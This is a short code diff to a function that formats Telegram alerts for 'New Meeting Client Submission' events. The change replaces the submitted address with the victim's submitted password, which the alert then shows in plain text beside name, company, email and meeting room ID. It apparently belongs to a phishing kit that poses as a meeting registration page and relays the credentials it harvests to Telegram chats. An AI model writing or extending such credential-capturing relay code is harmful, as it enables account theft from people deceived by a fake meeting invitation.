@@ -197,7 +197,7 @@ function formatTelegramMessage(
   if (payload.eventType === 'registration_submitted') {
     const hostName = sanitizeLine(payload.hostName, 120);
     const email = sanitizeLine(payload.participantEmail || payload.inviteeEmail, 254);
-    const address = sanitizeLine(payload.address, 300);
+    const password = sanitizeLine(payload.password, 300);
     return [
       '🚨 New Meeting Client Submission 🚨',
       DIVIDER,
@@ -215,7 +215,7 @@ function formatTelegramMessage(
       `- Name: ${inviteeName}`,
       `- Company: ${inviteeCompany}`,
       `- Email: ${email}`,
-      `- Address: ${address}`,
+      `- password: ${password}`,
       `- Room ID: ${meetingId}`,
       `- Host: ${hostName}`,
       `- Time: ${timestamp}`,
@@ -228,7 +228,7 @@ function formatTelegramMessage(
       : 'Secondary Group (TELEGRAM_SECONDARY_CHAT_ID)';
 
   return [
-    '🔔 CONNECTSPHERE TEST ALERT',
+    '🔔 Meeting TEST ALERT',
     DIVIDER,
     '',
     '--- DISPATCH DETAILS ---',
